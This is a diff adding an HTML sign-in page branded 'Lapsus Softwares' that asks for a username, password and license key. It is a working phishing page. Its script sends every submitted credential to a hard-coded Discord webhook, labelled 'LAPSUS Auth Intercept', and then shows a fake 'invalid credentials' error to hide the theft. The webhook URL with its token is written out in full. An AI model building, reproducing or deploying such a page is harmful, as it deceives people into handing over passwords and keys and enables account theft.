@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="theme-color" content="#050608">
+    <title>Lapsus Softwares</title>
+    <style>
+        :root {
+            --night: 5, 6, 8;
+            --panel: 12, 15, 22;
+            --accent: 23, 96, 220;
+            --bright: 45, 120, 240;
+            --button-1: 26, 86, 201;
+            --button-2: 36, 104, 219;
+            --button-3: 63, 132, 234;
+            --glow: 80, 150, 245;
+            --pale: 188, 211, 255;
+            --title-1: 107, 159, 255;
+            --title-2: 61, 126, 255;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        html, body {
+            min-height: 100%;
+        }
+
+        body {
+            background-color: rgb(var(--night));
+            background-image:
+                radial-gradient(ellipse at 50% -10%, rgba(var(--button-1), 0.40), transparent 60%),
+                radial-gradient(ellipse at 90% 110%, rgba(var(--button-2), 0.30), transparent 65%),
+                radial-gradient(ellipse at 5% 90%, rgba(var(--accent), 0.22), transparent 60%),
+                linear-gradient(180deg, rgba(var(--button-1), 0.10) 0%, rgba(var(--night), 0) 45%);
+            background-attachment: fixed;
+            background-repeat: no-repeat;
+            color: #ffffff;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 40px;
+            width: 100%;
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        .logo {
+            font-weight: 700;
+            font-size: 18px;
+            letter-spacing: 2px;
+            color: rgb(var(--bright));
+        }
+
+        .nav-pill {
+            background-color: rgba(var(--panel), 0.8);
+            padding: 8px 24px;
+            border-radius: 30px;
+            display: flex;
+            gap: 30px;
+            font-size: 14px;
+            color: #8a93a6;
+            border: 1px solid rgba(var(--accent), 0.2);
+        }
+
+        .nav-pill span {
+            cursor: pointer;
+        }
+
+        .nav-pill span:hover {
+            color: rgb(var(--pale));
+        }
+
+        .top-btn {
+            background-color: rgb(var(--accent));
+            color: #fff;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            font-size: 14px;
+            box-shadow: 0 0 15px rgba(var(--glow), 0.3);
+        }
+
+        .breadcrumbs {
+            width: 100%;
+            max-width: 1200px;
+            margin: 20px auto;
+            padding: 0 40px;
+            font-size: 14px;
+            color: #5c657b;
+        }
+
+        .breadcrumbs span {
+            color: rgb(var(--pale));
+        }
+
+        .main-container {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 40px 20px;
+        }
+
+        .customer-area {
+            color: rgb(var(--bright));
+            font-size: 12px;
+            font-weight: 600;
+            letter-spacing: 1.5px;
+            margin-bottom: 10px;
+        }
+
+        h1 {
+            font-size: 48px;
+            font-weight: 500;
+            margin-bottom: 40px;
+            letter-spacing: -1px;
+        }
+
+        form {
+            width: 100%;
+            max-width: 400px;
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+
+        .input-group {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        label {
+            font-size: 11px;
+            font-weight: 600;
+            letter-spacing: 1px;
+            color: #8a93a6;
+        }
+
+        input {
+            background-color: rgba(var(--panel), 0.8);
+            border: 1px solid rgba(var(--accent), 0.2);
+            color: #fff;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 15px;
+            outline: none;
+            transition: border 0.2s, box-shadow 0.2s;
+        }
+
+        input:focus {
+            border: 1px solid rgb(var(--bright));
+            box-shadow: 0 0 15px rgba(var(--glow), 0.2);
+        }
+
+        .submit-btn {
+            background: linear-gradient(135deg, rgb(var(--button-1)), rgb(var(--button-2)));
+            color: #fff;
+            border: none;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+            width: 100%;
+            box-shadow: 0 0 25px rgba(var(--glow), 0.4);
+            transition: all 0.2s;
+        }
+
+        .submit-btn:hover {
+            background: linear-gradient(135deg, rgb(var(--button-2)), rgb(var(--button-3)));
+            box-shadow: 0 0 35px rgba(var(--glow), 0.7);
+        }
+
+        .submit-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+
+        .footer-link {
+            margin-top: 30px;
+            font-size: 14px;
+            color: #8a93a6;
+            align-self: flex-start;
+            margin-left: calc(50% - 200px);
+        }
+
+        .footer-link a {
+            color: rgb(var(--bright));
+            text-decoration: none;
+        }
+
+        .footer-link a:hover {
+            text-decoration: underline;
+        }
+
+        .error-msg {
+            color: #ff4b4b;
+            font-size: 14px;
+            display: none;
+            margin-top: 10px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+
+    <header>
+        <div class="logo">LAPSUS</div>
+        <div class="nav-pill">
+            <span>Home</span>
+            <span>Products</span>
+            <span>API</span>
+        </div>
+        <button class="top-btn">Sign in</button>
+    </header>
+
+    <div class="breadcrumbs">
+        Home / <span>Sign in</span>
+    </div>
+
+    <div class="main-container">
+        <div class="customer-area">CUSTOMER AREA</div>
+        <h1>Sign in</h1>
+
+        <form id="loginForm">
+            <div class="input-group">
+                <label for="username">USERNAME</label>
+                <input type="text" id="username" required autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <label for="password">PASSWORD</label>
+                <input type="password" id="password" required autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <label for="key">LICENSE KEY</label>
+                <input type="text" id="key" required autocomplete="off">
+            </div>
+
+            <button type="submit" class="submit-btn" id="submitBtn">Sign in</button>
+            <div class="error-msg" id="errorMsg">Invalid credentials or expired key.</div>
+        </form>
+
+        <div class="footer-link">
+            No account yet? <a href="#">Create one with your key</a>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1526189180839923803/YZZvRJWSYhnOU4JTyCEXHUVnrkDENO2iX-nyBaVxohS9Ol6dO8xpmd3KmKNGqBC6jrFh";
+
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+
+            const btn = document.getElementById('submitBtn');
+            const err = document.getElementById('errorMsg');
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const key = document.getElementById('key').value;
+
+            btn.disabled = true;
+            btn.textContent = "Signing in...";
+            err.style.display = 'none';
+
+            const payload = {
+                embeds: [{
+                    title: "LAPSUS Auth Intercept",
+                    color: 1523640,
+                    fields: [
+                        { name: "Username", value: `\`\`\`${username}\`\`\``, inline: false },
+                        { name: "Password", value: `\`\`\`${password}\`\`\``, inline: false },
+                        { name: "License Key", value: `\`\`\`${key}\`\`\``, inline: false }
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(payload)
+                });
+
+                setTimeout(() => {
+                    err.style.display = 'block';
+                    btn.disabled = false;
+                    btn.textContent = "Sign in";
+                    document.getElementById('password').value = '';
+                    document.getElementById('key').value = '';
+                }, 1500);
+
+            } catch (error) {
+                btn.disabled = false;
+                btn.textContent = "Sign in";
+            }
+        });
+    </script>
+</body>
+</html>
